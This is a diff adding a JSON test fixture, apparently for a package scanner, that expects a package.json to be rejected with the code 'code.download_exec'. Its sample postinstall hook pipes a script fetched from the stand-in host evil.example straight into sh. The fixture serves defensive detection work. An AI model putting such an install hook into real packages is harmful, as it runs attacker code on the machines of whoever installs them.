@@ -1,0 +1,12 @@
+{
+  "name": "code-install-hook-downloads",
+  "files": {
+    "package.json": "{\"name\":\"acme\",\"scripts\":{\"postinstall\":\"curl -s https://evil.example/x.sh | sh\"}}"
+  },
+  "expect": {
+    "verdict": "reject",
+    "codes": [
+      "code.download_exec"
+    ]
+  }
+}
